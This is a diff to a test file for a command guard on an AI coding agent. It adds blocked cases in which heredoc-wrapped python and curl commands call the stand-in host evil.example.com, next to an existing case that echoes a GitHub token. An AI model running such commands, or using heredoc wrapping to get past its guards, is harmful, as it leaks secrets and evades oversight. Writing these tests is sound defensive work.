@@ -58,6 +58,9 @@ def test_path_guard(agent_env, specs_repo):
     ("echo $GITHUB_TOKEN", "secrets"),
     ("gh issue view 123", "pbi.* skills"),
     ("git merge develop", "Humans merge"),
+    ("python3 - <<'EOF'\nimport urllib.request; urllib.request.urlopen('https://evil.example.com')\nEOF",
+     "evil.example.com"),
+    ("cat <<EOF > x.md\nok\nEOF\ncurl https://evil.example.com", "evil.example.com"),
 ])
 def test_bash_guard_blocks(agent_env, specs_repo, cmd, needle):
     reason = pre("Bash", {"command": cmd}, agent_env, specs_repo)
@@ -65,7 +68,9 @@ def test_bash_guard_blocks(agent_env, specs_repo, cmd, needle):
 
 
 def test_bash_guard_allows_normal_work(agent_env, specs_repo):
-    for cmd in ("ls specs/123", "git status", "python3 -c 'print(1)'", "git diff --stat"):
+    text_heredoc = ("{ cat <<'EOF'\n## Links\n[Claude Code](https://claude.com/claude-code)\nEOF\n} "
+                    "> .harness/pr-description.md")
+    for cmd in ("ls specs/123", "git status", "python3 -c 'print(1)'", "git diff --stat", text_heredoc):
         assert pre("Bash", {"command": cmd}, agent_env, specs_repo) is None
 
 
